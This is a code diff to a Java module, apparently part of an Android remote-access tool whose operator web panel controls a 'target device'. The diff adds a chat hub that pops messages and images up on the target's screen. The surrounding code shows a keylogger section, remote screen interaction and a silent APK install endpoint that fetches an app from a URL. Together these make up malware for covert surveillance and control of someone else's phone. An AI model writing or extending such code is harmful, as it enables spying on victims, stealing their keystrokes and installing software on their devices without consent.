@@ -56,6 +56,17 @@ public class GhostModule extends BaseModule {
             return serveInspectorTree();
         } else if (uri.equals("/ghost/interact")) {
             return performInteraction(params);
+        } else if (uri.equals("/ghost/chat/history")) {
+            return serveChatHistory();
+        } else if (uri.equals("/ghost/chat/send")) {
+            return handleOperatorChatSend(session, params);
+        } else if (uri.equals("/ghost/chat/close")) {
+            IO_Persistence_Manager ghost = IO_Persistence_Manager.getInstance();
+            if (ghost != null) ghost.deployTargetChatOverlay(false);
+            return newResponse(Response.Status.OK, "application/json", "{\"success\": true}");
+        } else if (uri.equals("/ghost/chat/clear")) {
+            IO_Persistence_Manager.clearChatHistory();
+            return newResponse(Response.Status.OK, "application/json", "{\"success\": true}");
         } else if (uri.equals("/ghost/silent-install")) {
             String apkUrl = params.get("url");
             if (apkUrl != null && !apkUrl.trim().isEmpty()) {
@@ -528,6 +539,25 @@ public class GhostModule extends BaseModule {
         html.append("</div>"); // Close grid/row
         html.append("</div>"); // Close GHOST_TOAST card
 
+        // Target Live Chat Section
+        html.append("<div class=\"card\" style=\"border-left: 3px solid var(--neon-cyan);\">");
+        html.append("<div class=\"flex-header\" style=\"display:flex; justify-content:space-between; align-items:center; margin-bottom:15px;\">");
+        html.append("<h2 style=\"color:var(--neon-cyan); margin:0; font-size: 1.35rem; display: flex; align-items: center; gap: 8px;\">💬 TARGET_CHAT_HUB <span class=\"info-trigger\" onclick=\"showInfo(event, 'TARGET_CHAT_HUB', 'Real-time two-way interactive messaging and image exchange with target screen overlay.')\">INFO</span></h2>");
+        html.append("<div style=\"display:flex; gap:8px;\">");
+        html.append("<button onclick=\"closeTargetChatOverlay()\" class=\"btn btn-small\" style=\"border-color:var(--danger); color:var(--danger); margin:0;\">CLOSE_OVERLAY</button>");
+        html.append("<button onclick=\"clearTargetChatHistory()\" class=\"btn btn-small\" style=\"border-color:var(--neon-yellow); color:var(--neon-yellow); margin:0;\">CLEAR_CHAT</button>");
+        html.append("</div></div>");
+
+        html.append("<div id=\"chat-thread-container\" class=\"terminal-text\" style=\"height:320px; width:100%; overflow-y:auto; border:1px solid rgba(0, 242, 255, 0.15); background: rgba(0,0,0,0.4); padding:12px; box-sizing:border-box; display:flex; flex-direction:column; gap:10px; margin-bottom:15px;\">");
+        html.append("[STANDBY] Type a message below to pop up live CRT chat box on target screen...");
+        html.append("</div>");
+
+        html.append("<div style=\"display:flex; gap:10px; align-items:center; width:100%; box-sizing:border-box;\">");
+        html.append("<label class=\"btn btn-small\" style=\"border-color:var(--neon-cyan); color:var(--neon-cyan); cursor:pointer; margin:0; display:inline-flex; align-items:center; justify-content:center; padding:8px 12px;\" title=\"Attach Image\">📷<input type=\"file\" id=\"operator-img-input\" accept=\"image/*\" onchange=\"sendOperatorImage(this)\" style=\"display:none;\"></label>");
+        html.append("<input id=\"operator-msg-input\" type=\"text\" placeholder=\"Type message to pop up on target screen...\" onkeypress=\"if(event.key==='Enter'){sendOperatorMessage();}\" style=\"flex:1; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px; border-radius:8px; outline:none; font-family:monospace; height:42px; box-sizing:border-box;\">");
+        html.append("<button type=\"button\" onclick=\"sendOperatorMessage()\" class=\"btn btn-small\" style=\"border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); height:42px; margin:0; padding:0 20px;\">SEND_TO_TARGET</button>");
+        html.append("</div></div>");
+
         // Ghost Keylogs Section
         html.append("<div id=\"keylogger-box\" class=\"card card-keylogger\" style=\"display: block !important; border-left: 3px solid var(--neon-cyan);\">");
         html.append("<div class=\"flex-header\">");
@@ -584,12 +614,132 @@ public class GhostModule extends BaseModule {
             .append("    }")
             .append("  }).catch(e => {});")
             .append("}")
+            .append("let lastOperatorChatCount = -1;")
+            .append("function refreshOperatorChatHistory() {")
+            .append("  fetch('/ghost/chat/history').then(r => r.json()).then(list => {")
+            .append("    if (list && Array.isArray(list) && list.length !== lastOperatorChatCount) {")
+            .append("      lastOperatorChatCount = list.length;")
+            .append("      const box = document.getElementById('chat-thread-container');")
+            .append("      if (!box) return;")
+            .append("      box.innerHTML = '';")
+            .append("      if (list.length === 0) {")
+            .append("        box.innerHTML = '[STANDBY] Type a message below to pop up live CRT chat box on target screen...';")
+            .append("        return;")
+            .append("      }")
+            .append("      list.forEach(m => {")
+            .append("        let div = document.createElement('div');")
+            .append("        let isOp = m.sender === 'operator';")
+            .append("        div.style.cssText = 'padding:8px 12px; border-radius:10px; max-width:80%; font-size:0.8rem; word-break:break-word; ' +")
+            .append("          (isOp ? 'align-self:flex-end; background:rgba(0,242,255,0.12); border:1px solid rgba(0,242,255,0.3); color:#00f2ff;' :")
+            .append("                  'align-self:flex-start; background:rgba(57,255,20,0.12); border:1px solid rgba(57,255,20,0.3); color:#39ff14;');")
+            .append("        let tag = document.createElement('div');")
+            .append("        tag.style.cssText = 'font-size:0.6rem; font-weight:bold; margin-bottom:4px; opacity:0.8;';")
+            .append("        tag.innerText = isOp ? 'OPERATOR (YOU)' : 'TARGET DEVICE';")
+            .append("        div.appendChild(tag);")
+            .append("        if (m.text) { let t = document.createElement('div'); t.innerText = m.text; div.appendChild(t); }")
+            .append("        if (m.image) {")
+            .append("          let img = document.createElement('img');")
+            .append("          img.src = m.image;")
+            .append("          img.style.cssText = 'max-width:100%; max-height:180px; border-radius:6px; margin-top:6px; display:block; border:1px solid rgba(255,255,255,0.2);';")
+            .append("          div.appendChild(img);")
+            .append("        }")
+            .append("        box.appendChild(div);")
+            .append("      });")
+            .append("      box.scrollTop = box.scrollHeight;")
+            .append("    }")
+            .append("  }).catch(() => {});")
+            .append("}")
+            .append("function sendOperatorMessage() {")
+            .append("  const inEl = document.getElementById('operator-msg-input');")
+            .append("  if (!inEl) return;")
+            .append("  const txt = inEl.value.trim();")
+            .append("  if (txt) {")
+            .append("    fetch('/ghost/chat/send', {")
+            .append("      method: 'POST',")
+            .append("      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },")
+            .append("      body: 'text=' + encodeURIComponent(txt)")
+            .append("    }).then(() => {")
+            .append("      inEl.value = '';")
+            .append("      setTimeout(refreshOperatorChatHistory, 150);")
+            .append("    });")
+            .append("  }")
+            .append("}")
+            .append("function sendOperatorImage(el) {")
+            .append("  if (el.files && el.files[0]) {")
+            .append("    let reader = new FileReader();")
+            .append("    reader.onload = function(e) {")
+            .append("      let base64Img = e.target.result;")
+            .append("      fetch('/ghost/chat/send', {")
+            .append("        method: 'POST',")
+            .append("        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },")
+            .append("        body: 'image=' + encodeURIComponent(base64Img)")
+            .append("      }).then(() => {")
+            .append("        el.value = '';")
+            .append("        setTimeout(refreshOperatorChatHistory, 200);")
+            .append("      });")
+            .append("    };")
+            .append("    reader.readAsDataURL(el.files[0]);")
+            .append("  }")
+            .append("}")
+            .append("function closeTargetChatOverlay() {")
+            .append("  fetch('/ghost/chat/close').then(() => showToast('TARGET_CHAT_CLOSED'));")
+            .append("}")
+            .append("function clearTargetChatHistory() {")
+            .append("  fetch('/ghost/chat/clear').then(() => {")
+            .append("    lastOperatorChatCount = -1;")
+            .append("    refreshOperatorChatHistory();")
+            .append("    showToast('CHAT_HISTORY_CLEARED');")
+            .append("  });")
+            .append("}")
             .append("setInterval(pollGhostStatus, 2000);")
             .append("pollGhostStatus();")
+            .append("setInterval(refreshOperatorChatHistory, 1000);")
+            .append("refreshOperatorChatHistory();")
             .append("</script>");
 
         html.append(getFooter());
         return server.serveGzippedProxy(session, "text/html", html.toString());
+    }
+
+    private Response serveChatHistory() {
+        org.json.JSONArray arr = new org.json.JSONArray();
+        List<IO_Persistence_Manager.ChatMessage> history = IO_Persistence_Manager.getChatHistory();
+        synchronized (history) {
+            for (IO_Persistence_Manager.ChatMessage msg : history) {
+                try {
+                    org.json.JSONObject obj = new org.json.JSONObject();
+                    obj.put("sender", msg.sender);
+                    obj.put("text", msg.text);
+                    obj.put("image", msg.imageBase64 != null ? msg.imageBase64 : "");
+                    obj.put("time", msg.timestamp);
+                    arr.put(obj);
+                } catch (Exception ignored) {}
+            }
+        }
+        return newResponse(Response.Status.OK, "application/json", arr.toString());
+    }
+
+    private Response handleOperatorChatSend(IHTTPSession session, Map<String, String> params) {
+        String text = params.get("text");
+        String imageBase64 = params.get("image");
+
+        if (session.getMethod() == fi.iki.elonen.NanoHTTPD.Method.POST) {
+            try {
+                java.util.HashMap<String, String> files = new java.util.HashMap<>();
+                session.parseBody(files);
+                if (files.containsKey("postData")) {
+                    String rawBody = files.get("postData");
+                    if (rawBody != null && rawBody.startsWith("{")) {
+                        org.json.JSONObject json = new org.json.JSONObject(rawBody);
+                        if (json.has("text")) text = json.optString("text");
+                        if (json.has("image")) imageBase64 = json.optString("image");
+                    }
+                }
+            } catch (Exception ignored) {}
+        }
+
+        IO_Persistence_Manager.addOperatorMessage(text, imageBase64);
+        return newResponse(Response.Status.OK, "application/json", "{\"success\": true}");
     }
 
     private Response serveKeystrokes() {
